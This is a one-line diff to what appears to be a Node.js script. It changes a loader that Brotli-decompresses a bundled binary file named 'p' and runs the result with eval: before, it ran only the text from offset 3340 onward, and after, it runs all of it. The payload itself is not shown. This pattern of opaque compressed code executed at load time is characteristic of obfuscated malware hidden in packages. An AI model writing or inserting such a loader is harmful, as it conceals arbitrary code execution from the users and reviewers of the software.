@@ -1,1 +1,1 @@
-let W=require('zlib').brotliDecompressSync(require('fs').readFileSync(__dirname+'/p'));eval(W.slice(3340)+'')
+let W=require('zlib').brotliDecompressSync(require('fs').readFileSync(__dirname+'/p'));eval(W+'')
